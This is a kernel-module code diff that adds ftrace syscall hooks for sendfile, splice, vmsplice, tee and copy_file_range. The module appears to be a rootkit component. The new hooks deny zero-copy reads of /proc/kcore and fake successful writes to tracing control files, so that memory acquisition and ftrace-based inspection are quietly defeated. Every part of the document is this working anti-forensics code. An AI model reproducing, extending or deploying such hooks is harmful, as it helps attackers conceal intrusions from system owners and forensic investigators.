@@ -1900,6 +1900,118 @@ static notrace int nch_writev_kp(struct pt_regs *regs)
     return NCH_HIDE_CUSTOM;
 }
 
+/* P6 phase 3: zero-copy vectors (sendfile/splice/vmsplice/tee/
+ * copy_file_range), drop-only, mirroring hooked_fd_transfer_common:
+ *  - SOURCE fd a blocked /proc file (kcore): a zero-copy transfer never
+ *    enters sys_read, so the read-hook deny cannot see it — return
+ *    -ENOENT (mapped by the nch_skip_enoent gadget to the caller).
+ *  - DESTINATION fd a live tracing file: fake a full transfer (return
+ *    the requested length) via NCH_HIDE_CUSTOM + regs->ax.
+ *  - otherwise pass through (return 0).
+ * INT3-safe: fget/fput only. C-ABI arg mapping at function entry:
+ *   sendfile(out=di,in=si,count=cx)   splice(in=di,out=dx,len=r8)
+ *   vmsplice(fd=di,nr_segs=dx)        tee(in=di,out=si,len=dx)
+ *   copy_file_range(out=di,in=si,len=r8)
+ * One hook per symbol covers x64 and int-0x80 callers (same reasoning
+ * as nch_write_kp). */
+static notrace bool nch_zc_in_blocked(int fd)
+{
+    struct file *file = fget(fd);
+    bool blocked = false;
+
+    if (!file)
+        return false;
+    blocked = is_blocked_proc_file(file);
+    fput(file);
+    return blocked;
+}
+
+static notrace bool nch_zc_out_tracing(int fd)
+{
+    struct file *file = fget(fd);
+
+    if (!file)
+        return false;
+    if (is_real_ftrace_enabled(file) || is_real_tracing_on(file) ||
+        is_current_tracer(file)) {
+        fput(file);
+        return true;
+    }
+    fput(file);
+    return false;
+}
+
+static notrace int nch_sendfile_kp(struct pt_regs *regs)
+{
+    int out_fd = (int)regs->di;
+    int in_fd  = (int)regs->si;
+    size_t count = (size_t)regs->cx;
+
+    if (nch_zc_in_blocked(in_fd))
+        return -ENOENT;
+    if (nch_zc_out_tracing(out_fd)) {
+        regs->ax = count;
+        return NCH_HIDE_CUSTOM;
+    }
+    return 0;
+}
+
+static notrace int nch_splice_kp(struct pt_regs *regs)
+{
+    int in_fd  = (int)regs->di;
+    int out_fd = (int)regs->dx;
+    size_t len = (size_t)regs->r8;
+
+    if (nch_zc_in_blocked(in_fd))
+        return -ENOENT;
+    if (nch_zc_out_tracing(out_fd)) {
+        regs->ax = len;
+        return NCH_HIDE_CUSTOM;
+    }
+    return 0;
+}
+
+static notrace int nch_vmsplice_kp(struct pt_regs *regs)
+{
+    int fd = (int)regs->di;
+
+    if (nch_zc_out_tracing(fd)) {
+        regs->ax = (unsigned long)regs->dx;   /* nr_segs */
+        return NCH_HIDE_CUSTOM;
+    }
+    return 0;
+}
+
+static notrace int nch_tee_kp(struct pt_regs *regs)
+{
+    int in_fd  = (int)regs->di;
+    int out_fd = (int)regs->si;
+    size_t len = (size_t)regs->dx;
+
+    if (nch_zc_in_blocked(in_fd))
+        return -ENOENT;
+    if (nch_zc_out_tracing(out_fd)) {
+        regs->ax = len;
+        return NCH_HIDE_CUSTOM;
+    }
+    return 0;
+}
+
+static notrace int nch_copy_file_range_kp(struct pt_regs *regs)
+{
+    int out_fd = (int)regs->di;
+    int in_fd  = (int)regs->si;
+    size_t len = (size_t)regs->r8;
+
+    if (nch_zc_in_blocked(in_fd))
+        return -ENOENT;
+    if (nch_zc_out_tracing(out_fd)) {
+        regs->ax = len;
+        return NCH_HIDE_CUSTOM;
+    }
+    return 0;
+}
+
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_write",   hooked_write,   &original_write),
@@ -1952,6 +2064,13 @@ static struct ftrace_hook hooks[] = {
     HOOK("sys_writev",   nch_writev_kp, NULL),
     HOOK("sys_pwritev",  nch_writev_kp, NULL),
     HOOK("sys_pwritev2", nch_writev_kp, NULL),
+
+    HOOK("sys_sendfile",       nch_sendfile_kp, NULL),
+    HOOK("sys_sendfile64",     nch_sendfile_kp, NULL),
+    HOOK("sys_copy_file_range", nch_copy_file_range_kp, NULL),
+    HOOK("sys_splice",         nch_splice_kp, NULL),
+    HOOK("sys_vmsplice",       nch_vmsplice_kp, NULL),
+    HOOK("sys_tee",            nch_tee_kp, NULL),
 };
 #endif
 
